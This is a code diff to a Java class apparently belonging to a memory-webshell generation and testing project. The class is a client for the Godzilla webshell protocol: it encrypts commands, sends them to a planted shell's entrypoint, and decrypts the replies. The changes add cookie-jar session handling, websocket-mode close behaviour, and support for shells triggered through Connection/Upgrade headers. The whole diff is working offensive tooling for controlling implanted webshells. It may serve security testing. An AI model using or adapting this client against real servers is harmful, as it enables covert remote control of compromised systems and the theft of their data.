@@ -7,11 +7,11 @@ import lombok.SneakyThrows;
 import net.bytebuddy.ByteBuddy;
 import net.bytebuddy.dynamic.DynamicType;
 import okhttp3.*;
-import org.apache.commons.codec.binary.Base64;
-import org.apache.commons.codec.digest.DigestUtils;
-import org.apache.commons.io.IOUtils;
-import org.apache.commons.lang3.StringUtils;
-import org.apache.commons.lang3.tuple.Pair;
+import com.reajason.javaweb.utils.Base64Utils;
+import com.reajason.javaweb.utils.DigestUtils;
+import com.reajason.javaweb.utils.IOUtils;
+import com.reajason.javaweb.utils.StringUtils;
+import com.reajason.javaweb.utils.tuple.Pair;
 
 import javax.crypto.Cipher;
 import javax.crypto.spec.SecretKeySpec;
@@ -19,8 +19,13 @@ import java.io.*;
 import java.net.URLDecoder;
 import java.nio.ByteBuffer;
 import java.nio.charset.StandardCharsets;
+import java.util.ArrayList;
+import java.util.Collections;
 import java.util.HashMap;
+import java.util.LinkedHashMap;
+import java.util.List;
 import java.util.Map;
+import java.util.concurrent.ConcurrentHashMap;
 import java.util.zip.GZIPInputStream;
 import java.util.zip.GZIPOutputStream;
 
@@ -31,8 +36,51 @@ import java.util.zip.GZIPOutputStream;
 @Setter
 public class GodzillaManager implements Closeable {
 
-    private final OkHttpClient client = new OkHttpClient.Builder().build();
-    private String cookie = "";
+    private final Map<String, List<Cookie>> cookieStore = new ConcurrentHashMap<>();
+    private final OkHttpClient client = new OkHttpClient.Builder()
+            .cookieJar(new CookieJar() {
+                @Override
+                public void saveFromResponse(HttpUrl url, List<Cookie> cookies) {
+                    if (cookies.isEmpty()) {
+                        // 多数响应不会重复下发 Set-Cookie，不能把已有会话 cookie 清掉
+                        return;
+                    }
+                    cookieStore.compute(url.host(), (host, existing) -> {
+                        Map<String, Cookie> byName = new LinkedHashMap<>();
+                        if (existing != null) {
+                            for (Cookie cookie : existing) {
+                                byName.put(cookie.name(), cookie);
+                            }
+                        }
+                        long now = System.currentTimeMillis();
+                        for (Cookie cookie : cookies) {
+                            if (cookie.expiresAt() < now) {
+                                byName.remove(cookie.name());
+                            } else {
+                                byName.put(cookie.name(), cookie);
+                            }
+                        }
+                        return new ArrayList<>(byName.values());
+                    });
+                }
+
+                @Override
+                public List<Cookie> loadForRequest(HttpUrl url) {
+                    List<Cookie> cookies = cookieStore.get(url.host());
+                    if (cookies == null) {
+                        return Collections.emptyList();
+                    }
+                    long now = System.currentTimeMillis();
+                    List<Cookie> matched = new ArrayList<>();
+                    for (Cookie cookie : cookies) {
+                        if (cookie.expiresAt() >= now && cookie.matches(url)) {
+                            matched.add(cookie);
+                        }
+                    }
+                    return matched;
+                }
+            })
+            .build();
     private String entrypoint;
     private String key;
     private String pass;
@@ -40,6 +88,7 @@ public class GodzillaManager implements Closeable {
     private Request request;
     private boolean http;
     private boolean ws;
+    private String upgradeProtocol;
     private Map<String, String> headers = new HashMap<>();
 
     public static Pair<String, String> getKeyMd5(String key, String pass) {
@@ -99,7 +148,7 @@ public class GodzillaManager implements Closeable {
         String result = responseBody.substring(i + 16);
         int lastIndex = result.indexOf(md5.substring(16));
         result = result.substring(0, lastIndex);
-        byte[] bytes = Base64.decodeBase64(result);
+        byte[] bytes = Base64Utils.decodeBase64(result);
         byte[] x = aes(key, bytes, false);
         GZIPInputStream gzipInputStream = new GZIPInputStream(new ByteArrayInputStream(x));
         return IOUtils.toString(gzipInputStream, StandardCharsets.UTF_8);
@@ -116,7 +165,7 @@ public class GodzillaManager implements Closeable {
 
         }
         Map<String, String> map = new HashMap<>();
-        byte[] bytes = Base64.decodeBase64(p);
+        byte[] bytes = Base64Utils.decodeBase64(p);
         byte[] x = aes(key, bytes, false);
         ByteArrayInputStream tStream = new ByteArrayInputStream(x);
         ByteArrayOutputStream tp = new ByteArrayOutputStream();
@@ -164,7 +213,7 @@ public class GodzillaManager implements Closeable {
 
     private Response post(byte[] bytes) throws IOException {
         byte[] aes = aes(this.key, bytes, true);
-        String base64String = Base64.encodeBase64String(aes);
+        String base64String = Base64Utils.encodeBase64String(aes);
         RequestBody requestBody = new FormBody.Builder()
                 .add(this.pass, base64String)
                 .build();
@@ -172,8 +221,10 @@ public class GodzillaManager implements Closeable {
                 .url(this.entrypoint)
                 .post(requestBody)
                 .headers(Headers.of(this.headers));
-        if (StringUtils.isNotBlank(cookie)) {
-            builder.header("Cookie", cookie);
+        if (upgradeProtocol != null) {
+            // Upgrade 响应返回后连接被容器接管并关闭，留在池里的旧连接不能再用于下一次请求
+            builder.header("Connection", "Upgrade").header("Upgrade", upgradeProtocol);
+            client.connectionPool().evictAll();
         }
         return client.newCall(builder.build()).execute();
     }
@@ -183,10 +234,6 @@ public class GodzillaManager implements Closeable {
         byte[] bytes = generateGodzilla();
         if (isHttp()) {
             try (Response response = post(bytes)) {
-                String setCookie = response.header("Set-Cookie");
-                if (setCookie != null && setCookie.contains("JSESSIONID=")) {
-                    cookie = setCookie.substring(setCookie.indexOf("JSESSIONID="), setCookie.indexOf(";"));
-                }
                 System.out.println(response.body().string().trim());
                 return true;
             }
@@ -232,6 +279,11 @@ public class GodzillaManager implements Closeable {
 
     @Override
     public void close() throws IOException {
+        // ws 模式的连接由客户端自己关闭；再向 ws:// 地址发 HTTP POST 只会在服务端
+        // 留下一次对 websocket 入口的 404
+        if (!isHttp()) {
+            return;
+        }
         byte[] bytes = generateMethodCallBytes("close");
         try (Response response = post(bytes)) {
             if (response.isSuccessful()) {
@@ -260,6 +312,7 @@ public class GodzillaManager implements Closeable {
         private String entrypoint;
         private String key;
         private String pass;
+        private String upgradeProtocol;
 
         public GodzillaManagerBuilder entrypoint(String entrypoint) {
             this.entrypoint = entrypoint;
@@ -281,10 +334,20 @@ public class GodzillaManager implements Closeable {
             return this;
         }
 
+        /**
+         * Upgrade 型内存马：请求带 {@code Connection: Upgrade} / {@code Upgrade: <protocol>}，
+         * protocol 为 shell 类名。
+         */
+        public GodzillaManagerBuilder upgradeProtocol(String upgradeProtocol) {
+            this.upgradeProtocol = upgradeProtocol;
+            return this;
+        }
+
         public GodzillaManager build() {
             GodzillaManager manager = new GodzillaManager();
             manager.setEntrypoint(entrypoint);
             manager.setPass(pass);
+            manager.setUpgradeProtocol(upgradeProtocol);
             Pair<String, String> keyMd5 = getKeyMd5(key, pass);
             manager.setKey(keyMd5.getLeft());
             manager.setMd5(keyMd5.getRight());
